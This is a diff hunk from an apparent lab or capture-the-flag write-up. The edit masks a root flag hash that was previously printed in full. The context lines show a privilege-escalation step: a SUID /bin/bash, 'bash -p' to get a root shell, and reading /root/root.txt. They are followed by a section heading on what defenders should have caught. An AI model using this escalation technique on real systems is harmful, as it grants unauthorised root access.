@@ -94,7 +94,7 @@ ls -la /bin/bash
 # -rwsr-xr-x 1 root root ... /bin/bash
 bash -p
 bash-5.1# cat /root/root.txt
-# c75535e96f3ac324531a32367b6e7872
+# c7553***************************
 ```
 
 ## What a defender should have caught
